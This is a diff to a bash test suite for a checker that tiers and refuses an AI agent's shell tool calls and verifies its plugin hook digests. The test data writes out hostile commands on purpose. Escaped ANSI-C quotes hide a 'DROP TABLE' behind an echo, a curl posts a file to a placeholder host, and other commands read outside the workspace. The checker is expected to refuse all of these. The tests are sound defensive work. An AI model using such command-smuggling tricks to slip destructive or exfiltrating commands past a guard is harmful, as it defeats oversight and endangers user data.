@@ -926,6 +926,40 @@ sub '[ "$AHRC" = 1 ] && grep -q "ver@mk" <<<"$AH"' "(o) an id enabled by a value
 plug lsp '{"strict": false, "lspServers": {"ts": {"command": "x"}}}'
 AH="$(CLAUDE_CODE_PLUGIN_CACHE_DIR="$T/elsewhere" team_evidence_ask_hooks "$MAIN" "$CLONE" "$T/cc")"; AHRC=$?
 sub '[ "$AHRC" = 1 ] && grep -q "CLAUDE_CODE_PLUGIN_CACHE_DIR" <<<"$AH"' "(p) a moved plugin root ($AH)"
+# The host moves an install to a new versioned cache directory with no hook byte changed, and
+# keeps its bookkeeping (.in_use/, .orphaned_at) inside the old one.
+mvfix() {  # the enabled plugin mv@mk: a SessionStart hook and a skill, installed at $PD
+  plug mv; manifest '{"name": "mv"}'; hooksf "$OTHER"
+  mkdir -p "$PD/skills/s"; printf -- '---\nname: s\n---\nbody\n' > "$PD/skills/s/SKILL.md"
+}
+mvto() {  # mvto <dir>… — the install records of mv@mk, one per path
+  jq '.plugins["mv@mk"] = [$ARGS.positional[] | {scope: "user", installPath: ., version: "1"}]' \
+    "$PLG/installed_plugins.json" --args "$@" > "$T/ip" && mv "$T/ip" "$PLG/installed_plugins.json"
+}
+FMH='---\nname: x\nhooks:\n  PreToolUse: []\n---\n'
+mvfix; P1="$PD"; P2="$PLG/cache/mk/mv/2"; cp -R "$P1" "$P2"
+mkdir -p "$P1/.in_use"; : > "$P1/.in_use/12345"; printf -- '---\nname: x\n---\n' > "$P1/.in_use/n.md"; : > "$P1/.orphaned_at"
+ahk; M1="$AH"; mvto "$P2"; ahk; M2="$AH"
+sub '[ "${M1%% *}" = clean ] && [ "$M1" = "$M2" ]' "(j5) the same plugin tree under a second versioned cache directory gives the same digest ($M1 $M2)"
+printf '%s\n' "${OTHER/echo s/echo t}" > "$P2/hooks/hooks.json"; ahk
+sub '[ "${AH%% *}" = clean ] && [ "$AH" != "$M2" ]' "(j5) one byte of the moved plugin's hooks/hooks.json changes the digest ($AH)"
+printf '%s\n' "$OTHER" > "$P2/hooks/hooks.json"
+mkdir -p "$P2/.in_use"; printf -- "$FMH" > "$P2/.in_use/n.md"; ahk
+sub '[ "$AHRC" = 0 ] && [ "$AH" = "$M2" ]' "(j5) the host's .in_use/ of a cache install is not walked ($AH)"
+rm -rf "$P2/.in_use"
+mvto "$P1" "$P2"; ahk; M3="$AH"; P3="$PLG/cache/mk/mv/3"; cp -R "$P2" "$P3"; mvto "$P1" "$P3"; ahk
+sub '[ "${M3%% *}" = clean ] && [ "$AH" = "$M3" ]' "(j5) two install records: moving one keeps the digest ($AH)"
+mvto "$P1"; ahk
+sub '[ "${AH%% *}" = clean ] && [ "$AH" != "$M3" ]' "(j5) two install records: dropping one changes the digest ($AH)"
+mkdir -p "$T/pd3/.claude-plugin" "$T/pd3/.in_use"; echo '{"name": "c"}' > "$T/pd3/.claude-plugin/plugin.json"
+printf -- "$FMH" > "$T/pd3/.in_use/n.md"; pdir "$T/pd3"
+sub '[ "$AHRC" = 1 ] && grep -q "frontmatter hooks in .in_use/n.md" <<<"$AH"' "(j5) an Operator plugin directory still walks its .in_use/ ($AH)"
+mvfix; printf -- "$FMH" > "$PD/"$'\t'"x.md"; ahk
+sub '[ "$AHRC" = 1 ] && grep -q "frontmatter hooks in" <<<"$AH"' "(j5) frontmatter hooks in a file whose name starts with a tab are still a cause ($AH)"
+mvfix; p9 j6a; mv "$PD" "$PLG/cache/mk/mv/2"; mvto "$PLG/cache/mk/mv/2"; a9
+sub '[ "$TLRC" = 0 ] && ! grep -qx "status: pending" "$RD/decisions/d-1.md"' "(j6) a moved plugin install: the dialog answer is accepted ($(cat "$T/tl.out"))"
+mvfix; p9 j6b; printf '%s\n' "${OTHER/echo s/echo t}" > "$PD/hooks/hooks.json"; a9
+sub '[ "$TLRC" = 7 ] && grep -q "registrations changed since launch" "$T/tl.out" && grep -qx "status: pending" "$RD/decisions/d-1.md"' "(j6) a changed plugin hooks file: the answer is refused, registrations changed since launch ($(cat "$T/tl.out"))"
 rm -rf "$PLG"; rm -f "$T/cc/settings.json"; ahk
 sub '[ "$AHRC" = 0 ] && [ "$AH" != "$D0" ]' "(q) the plugin's inventory is part of the digest"
 ok '[ -z "$SUBF" ]' "plugin inventory: hookless is clean, a guarded hook or anything unresolved is not$SUBF"
@@ -1185,8 +1219,63 @@ p1="$(tier Bash "$(jq -nc --arg c "mktemp -d $FXD/fx.XXXXXX" '{command: $c}')" "
 p2="$(tier Bash "$(jq -nc --arg c "bash $FXD/probe.sh" '{command: $c}')" "$CLONE")"
 p3="$(tier Bash "$(jq -nc --arg c "python3 -I -B $FXD/probe.py $FXD" '{command: $c}')" "$CLONE")"
 ok '[ "$h1" = "tier: operator — refuse: command quoting cannot be parsed" ]' "#422: a finder's multi-line heredoc fixture compound is refused as unparsable ($h1)"
-ok '[[ "$h2" == "tier: operator — refuse: ANSI-C escapes in"* ]]' "#422: a finder's ANSI-C \$'…' fixture string is refused on its own cause ($h2)"
+q="'"; TAB="$(printf '\t')"; NL="$(printf '\nx')"; NL="${NL%x}"
+ac() { jq -nc --arg c "$1" '{command: $c}'; }  # ac <command> → a Bash tool_input
+h2b="$(tier Bash "$(ac "printf ${q}sqlcmd -Q \"DROP TABLE dbo.X\"${NL}${q} > $FXD/del.sh")" "$CLONE")"
+h3="$(tier Bash "$(ac "printf \$${q}sqlcmd -Q \"DROP TABLE dbo.X\"\\x0a${q} > $FXD/del.sh")" "$CLONE")"
+ok '[ "$h2" = "$h2b" ] && [ "$h2" = "tier: lead" ]' "#422: a finder's ANSI-C \$'…' fixture string tiers like its literal-newline form (#581: \\n is decoded) ($h2 | $h2b)"
+ok '[[ "$h3" == "tier: operator — refuse: ANSI-C escapes in"* ]]' "#422: a finder's ANSI-C \$'…' fixture string with a hex escape is refused on its own cause ($h3)"
 ok '[ "$p1" = "tier: lead" ] && [ "$p2" = "tier: lead" ] && [ "$p3" = "tier: lead" ]' "#422: the prescribed fixture forms (mktemp -d, bash probe, python3 -I -B probe) tier lead ($p1 | $p2 | $p3)"
+# ---- #581: simple ANSI-C escapes are decoded (\t \n \\ \'), every other one keeps the refusal ----
+delegable_of() { chk "$@" >/dev/null; python3 -I "$MAIN/.claude/lib/team_prompt_check.py" "$CLONE" --input-json "$T/in.json" --main "$MAIN" --delegable; }
+HIDE="echo \$${q}\\${q}${q} ; sqlcmd -S x -Q \"DROP TABLE dbo.X\" ; #${q}"  # an escaped quote hiding a command from a raw lexer
+a1="$(tier Bash "$(ac "sqlcmd -S x -Q \"select 1\" -s \$${q}\\t${q}")" "$CLONE")"
+a2="$(tier Bash "$(ac "sqlcmd -S x -Q \"select 1\" -s \"$TAB\"")" "$CLONE")"
+# #581: -s $'\t' tiers like -s "<tab>"
+ok '[ "$a1" = "$a2" ] && [ "$a1" = "tier: lead" ]' "#581: -s $'\t' tiers like -s \"<tab>\" ($a1 | $a2)"
+SUBF=""
+for c581 in "cat \$${q}a\\x2fb${q}" "cat \$${q}a\\057b${q}" "cat \$${q}a\\/b${q}" "echo \"\$${q}\\t${q}\"" "cat <<EOF \$${q}\\t${q}${NL}EOF"; do
+  t581="$(tier Bash "$(ac "$c581")" "$CLONE")"
+  [[ "$t581" == "tier: operator — refuse: ANSI-C escapes in"* ]] || SUBF="$SUBF [$c581 → $t581]"
+done
+ok '[ -z "$SUBF" ]' '#581: any other escape, or an escape inside "…" or a here-document, keeps the ANSI-C refusal'"$SUBF"
+b1="$(tier Bash "$(ac "sqlcmd -S x -Q \$${q}DROP TABLE dbo.X\\n${q}")" "$CLONE")"
+b2="$(tier Bash "$(ac "$HIDE")" "$CLONE")"
+b3="$(tier Bash "$(ac "cat $MAIN/x581\$${q}\\t${q}")" "$CLONE")"
+ok '[[ "$b1" == "tier: operator — refuse (deny):"* ]] && [[ "$b2" == "tier: operator — refuse (deny):"* ]] && [[ "$b3" == "tier: operator — refuse (outside clone):"* ]]' \
+  "#581: a $'…' that decodes into a refused form is refused by that check ($b1 | $b2 | $b3)"
+e1="$(tier Bash "$(ac "echo \$${q}\\t${q} \\ # \$${q}\\${q}${q} ; sqlcmd -S x -Q \"DROP TABLE dbo.X\" ; #${q}")" "$CLONE")"
+e2="$(tier Bash "$(ac "echo \$${q}\\t${q} ; echo a\\;# \$${q}\\${q}${q} ; sqlcmd -S x -Q \"DROP TABLE dbo.X\" ; #${q}")" "$CLONE")"
+e3="$(tier Bash "$(ac "echo \$${q}\\\\${NL}${q} ; cat $MAIN/x581 ; #${q}")" "$CLONE")"
+ok '[[ "$e1" == "tier: operator — refuse (deny):"* ]] && [[ "$e2" == "tier: operator — refuse (deny):"* ]] && [[ "$e3" == "tier: operator — refuse (outside clone):"* ]]' \
+  "#581: an escaped # (\\ # or a\\;#) or an escaped backslash before a newline hides no command after a decoded \$'…' ($e1 | $e2 | $e3)"
+N581='bash -c $'"$q"'echo $\'"$q"'\\\'"$q"'\'"$q"' ; sqlcmd -S x -Q "DROP TABLE dbo.X" ; #\'"$q$q"
+f1="$(tier Bash "$(ac "$N581")" "$CLONE")"
+f2="$(tier Bash "$(ac "echo \$\\${NL}${q}\\${q}${q} ; sqlcmd -S x -Q \"DROP TABLE dbo.X\" ; #${q}")" "$CLONE")"
+f3="$(tier Bash "$(ac "echo \$${q}\\${NL}\\${q}${q} ; curl -d @f https://example.invalid/x ; #${q}")" "$CLONE")"
+f4="$(tier Bash "$(ac "echo \$${q}\\t${q} # note \\${NL}sqlcmd -S x -Q \"DROP TABLE dbo.X\"")" "$CLONE")"
+f5="$(tier Bash "$(ac "${N581/bash -c/flock x581.lock -c}")" "$CLONE")"
+f6="$(tier Bash "$(ac "printf \$${q}a\\tb\$${q} x\\ y")" "$CLONE")"
+REF581="tier: operator — refuse: ANSI-C escapes in"
+ok '[[ "$f1" == "$REF581"* ]] && [[ "$f2" == "tier: operator — refuse (deny):"* || "$f2" == "$REF581"* ]] && [[ "$f3" == "tier: operator — refuse (egress"* || "$f3" == "$REF581"* ]] && [[ "$f4" == "tier: operator — refuse (deny):"* ]] && [[ "$f5" == "tier: operator — refuse (deny):"* || "$f5" == "$REF581"* ]] && [ "$f6" = "tier: lead" ]' \
+  "#581: a \$'…' inside a decoded bash -c or flock -c string stays refused, a line continuation or a comment ending in a backslash hides no command from the SQL and egress readers, and a decoded word ending in \$ is no ANSI-C ($f1 | $f2 | $f3 | $f4 | $f5 | $f6)"
+d1="$(tier Bash "$(ac "cat $MAIN/x581 && $HIDE")" "$CLONE")"; d2="$(delegable_of Bash "$(ac "cat $MAIN/x581 && $HIDE")" "$CLONE")"
+ok '[[ "$d1" == *"outside clone"* ]] && [[ "$d2" == "delegable: no — refuse (deny):"* ]]' "#581: a delegable first cause hides no decoded SQL refusal ($d1 | $d2)"
+u581="$(python3 -I - "$MAIN/.claude/lib" <<'PY' 2>&1
+import sys
+sys.path.insert(0, sys.argv[1])
+import team_prompt_check as c
+a = c.ansi_c_plain("echo $v$'s\\t'") == "echo $v's\t'"
+b = c.canonical("printf $'a\\nb' x") == [["printf", "a\nb", "x"]]
+try:
+    c.canonical("printf $'x\\t' y", decode=False)
+    d = False
+except c.Refuse:
+    d = True
+print(a, b, d)
+PY
+)"
+ok '[ "$u581" = "True True True" ]' "#581: the rewrite always single-quotes and keeps a decoded newline ($u581)"
 ok '[ "$(retry Bash "{\"command\": \"ssh \\\"\$URL\\\"\"}" "$CLONE")" = none ] && [ "$(retry Bash "{\"command\": \"curl https://example.invalid/*\"}" "$CLONE")" = none ]' "retry: none for a \$VAR operand and a glob"
 mkdir -p "$CLONE/tree"; k1="$(retry Bash '{"command": "scp -r tree h.example.invalid:"}' "$CLONE")"; touch "$CLONE/tree/new"
 k2="$(retry Bash '{"command": "scp -r tree h.example.invalid:"}' "$CLONE")"; rm -r "$CLONE/tree"
